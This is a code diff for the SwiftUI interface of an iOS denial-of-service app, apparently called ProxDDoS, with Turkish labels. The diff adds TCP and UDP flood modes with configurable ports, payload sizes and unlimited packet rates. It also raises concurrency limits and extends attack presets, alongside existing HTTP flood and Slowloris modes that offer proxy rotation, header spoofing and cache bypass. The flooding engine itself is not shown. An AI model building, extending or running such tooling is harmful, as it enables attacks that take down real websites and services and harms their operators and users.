@@ -30,6 +30,13 @@ struct ProxDDoSView: View {
     @State private var wordlistText = ""
     @State private var slowCount: Double = 200
     @State private var slowKeepAlive: Double = 10
+    // TCP / UDP
+    @State private var tcpPort: Double = 80
+    @State private var tcpPayloadSize: Double = 64
+    @State private var udpPort: Double = 53
+    @State private var udpPayloadSize: Double = 512
+    @State private var udpPPS: Double = 0
+    // UI
     @State private var showProxy = false
     @State private var showHealth = false
     @State private var showLogs = false
@@ -89,7 +96,7 @@ struct ProxDDoSView: View {
         Form {
             modeSection
             targetSection
-            preflightSection
+            if mode.needsProxy { preflightSection }
             if mode == .httpFlood {
                 profileSection
                 headerSection
@@ -97,11 +104,15 @@ struct ProxDDoSView: View {
             paramsSection
             if mode == .httpFlood {
                 advancedSection
-            } else {
+            } else if mode == .slowloris {
                 slowlorisSection
+            } else if mode == .tcpFlood {
+                tcpSection
+            } else if mode == .udpFlood {
+                udpSection
             }
             presetSection
-            proxySection
+            if mode.needsProxy { proxySection }
             liveSection
             if showChart { chartSection }
             if showLogs { logSection }
@@ -120,7 +131,10 @@ struct ProxDDoSView: View {
 
     @ViewBuilder private var targetSection: some View {
         Section("Hedef") {
-            TextField("https://ornek.com — virgülle çoklu", text: $target, axis: .vertical)
+            TextField(mode.needsProxy
+                      ? "https://ornek.com — virgülle çoklu"
+                      : "ornek.com",
+                      text: $target, axis: .vertical)
                 .textInputAutocapitalization(.never)
                 .autocorrectionDisabled()
                 .keyboardType(.URL)
@@ -187,9 +201,9 @@ struct ProxDDoSView: View {
 
     @ViewBuilder private var paramsSection: some View {
         Section("Parametreler") {
-            if mode == .httpFlood {
+            if mode == .httpFlood || mode == .tcpFlood || mode == .udpFlood {
                 HStack { Text("Eşzamanlılık"); Spacer(); Text("\(Int(concurrency))").monospacedDigit() }
-                Slider(value: $concurrency, in: 1...512, step: 1)
+                Slider(value: $concurrency, in: 1...2048, step: 1)
             }
             HStack { Text("Süre"); Spacer(); Text("\(Int(duration)) sn").monospacedDigit() }
             Slider(value: $duration, in: 5...600, step: 5)
@@ -206,7 +220,7 @@ struct ProxDDoSView: View {
             Toggle("Yanıt gövdesini atla (sadece header)", isOn: $skipBody)
             Toggle("Cache bypass (rastgele query)", isOn: $randomizePath)
             Toggle("Method rotasyonu", isOn: $methodRotation)
-            Toggle("Header realizmi (XFF/X-Real-IP)", isOn: $headerRealism)
+            Toggle("Header realizmi (XFF/X-Real-IP/Cookie/Referer)", isOn: $headerRealism)
             HStack { Text("Retry (429/503)"); Spacer(); Text("\(Int(retryMax))").monospacedDigit() }
             Slider(value: $retryMax, in: 0...5, step: 1)
             Toggle("Rate limit", isOn: $rateLimitOn)
@@ -237,7 +251,31 @@ struct ProxDDoSView: View {
             Slider(value: $slowCount, in: 10...2000, step: 10)
             HStack { Text("Keep-alive"); Spacer(); Text("\(Int(slowKeepAlive)) sn").monospacedDigit() }
             Slider(value: $slowKeepAlive, in: 2...60, step: 1)
-            Text("Yarım açık bağlantılar header'ları yavaşça gönderir; sunucu worker'larını tıkar. Proxy kullanılmaz.")
+            Text("Hedef https ise otomatik TLS handshake. Proxy kullanılmaz.")
+                .font(.caption2).foregroundStyle(.secondary)
+        }
+    }
+
+    @ViewBuilder private var tcpSection: some View {
+        Section("TCP Flood") {
+            HStack { Text("Port"); Spacer(); Text("\(Int(tcpPort))").monospacedDigit() }
+            Slider(value: $tcpPort, in: 1...65535, step: 1)
+            HStack { Text("Payload boyutu (byte)"); Spacer(); Text("\(Int(tcpPayloadSize))").monospacedDigit() }
+            Slider(value: $tcpPayloadSize, in: 1...65535, step: 1)
+            Text("Her bağlantı açılır, payload gönderilir, kapatılır. Proxy kullanılmaz.")
+                .font(.caption2).foregroundStyle(.secondary)
+        }
+    }
+
+    @ViewBuilder private var udpSection: some View {
+        Section("UDP Flood") {
+            HStack { Text("Port"); Spacer(); Text("\(Int(udpPort))").monospacedDigit() }
+            Slider(value: $udpPort, in: 1...65535, step: 1)
+            HStack { Text("Payload boyutu (byte)"); Spacer(); Text("\(Int(udpPayloadSize))").monospacedDigit() }
+            Slider(value: $udpPayloadSize, in: 1...65000, step: 1)
+            HStack { Text("PPS (0 = sınırsız)"); Spacer(); Text("\(Int(udpPPS))").monospacedDigit() }
+            Slider(value: $udpPPS, in: 0...50000, step: 100)
+            Text("Fire-and-forget UDP datagramları. Proxy kullanılmaz.")
                 .font(.caption2).foregroundStyle(.secondary)
         }
     }
@@ -279,7 +317,7 @@ struct ProxDDoSView: View {
                 }
             }
             if store.socksAuthWarnings > 0 {
-                Text("\(store.socksAuthWarnings) SOCKS5 proxy kimlik bilgisi içeriyor — iOS CFNetwork bunu desteklemez; IP-whitelist gerekir.")
+                Text("\(store.socksAuthWarnings) SOCKS5 auth proxy atlandı (havuza alınmadı, iOS desteklemiyor).")
                     .font(.caption2).foregroundStyle(.orange)
             }
         }
@@ -304,6 +342,9 @@ struct ProxDDoSView: View {
             row("p50 / p95 / p99",
                 "\(engine.stats.p50) / \(engine.stats.p95) / \(engine.stats.p99) ms")
             if mode == .slowloris { row("Aktif bağlantı", "\(engine.slowlorisActive)") }
+            if mode == .tcpFlood || mode == .udpFlood {
+                row("Aktif bağlantı", "\(engine.activeConnections)")
+            }
             if !engine.errors.isEmpty {
                 let list = engine.errors.map { "\($0.key.rawValue): \($0.value)" }
                     .sorted().joined(separator: "  ")
@@ -425,7 +466,8 @@ struct ProxDDoSView: View {
             .filter { !$0.isEmpty }
         var urls: [URL] = []
         for p in parts {
-            guard let comps = URLComponents(string: p),
+            let raw = mode.needsProxy ? p : "http://\(p)"
+            guard let comps = URLComponents(string: raw),
                   let scheme = comps.scheme?.lowercased(),
                   scheme == "http" || scheme == "https",
                   let host = comps.host, !host.isEmpty,
@@ -459,13 +501,20 @@ struct ProxDDoSView: View {
                 .map { String($0).trimmingCharacters(in: .whitespaces) }
                 .filter { !$0.isEmpty },
             slowlorisCount: Int(slowCount),
-            slowlorisKeepAlive: slowKeepAlive)
+            slowlorisKeepAlive: slowKeepAlive,
+            tcpPort: UInt16(clamping: Int(tcpPort)),
+            tcpPayloadSize: Int(tcpPayloadSize),
+            udpPort: UInt16(clamping: Int(udpPort)),
+            udpPayloadSize: Int(udpPayloadSize),
+            udpPPS: udpPPS)
         engine.start(options: opts)
     }
 
     private func savePreset() {
+        let trimmed = presetName.trimmingCharacters(in: .whitespaces)
+        guard !trimmed.isEmpty else { return }
         let p = AttackPreset(
-            name: presetName.trimmingCharacters(in: .whitespaces),
+            name: trimmed,
             mode: mode.rawValue,
             target: target,
             method: method,
@@ -488,7 +537,12 @@ struct ProxDDoSView: View {
             wordlist: wordlistText,
             slowCount: slowCount,
             slowKeepAlive: slowKeepAlive,
-            autoRecoveryOn: autoRecoveryOn)
+            autoRecoveryOn: autoRecoveryOn,
+            tcpPort: tcpPort,
+            tcpPayloadSize: tcpPayloadSize,
+            udpPort: udpPort,
+            udpPayloadSize: udpPayloadSize,
+            udpPPS: udpPPS)
         presets.append(p)
         PresetStore.save(presets)
         presetName = ""
@@ -518,6 +572,11 @@ struct ProxDDoSView: View {
         slowCount = p.slowCount
         slowKeepAlive = p.slowKeepAlive
         autoRecoveryOn = p.autoRecoveryOn
+        tcpPort = p.tcpPort ?? 80
+        tcpPayloadSize = p.tcpPayloadSize ?? 64
+        udpPort = p.udpPort ?? 53
+        udpPayloadSize = p.udpPayloadSize ?? 512
+        udpPPS = p.udpPPS ?? 0
     }
 
     private func remove(_ p: AttackPreset) {
@@ -607,7 +666,7 @@ struct HealthView: View {
                             Text(String(format: "%.0f%%", h.okEWMA * 100))
                                 .font(.caption).foregroundStyle(h.okEWMA > 0.5 ? .green : .red)
                         }
-                        Text("deneme: \(h.attempts) · başarı: \(h.successes) · lat: \(Int(h.latEWMA))ms · skor: \(String(format: "%.2f", h.score))")
+                        Text("deneme: \(h.attempts) · başarı: \(h.successes) · lat: \(Int(h.latEWMA))ms · skor: \(String(format: "%.2f", h.score)) · uçuşta: \(h.inFlight)")
                             .font(.caption2).foregroundStyle(.secondary)
                         if h.cooldownUntil > Date() {
                             Text("soğumada").font(.caption2).foregroundStyle(.orange)
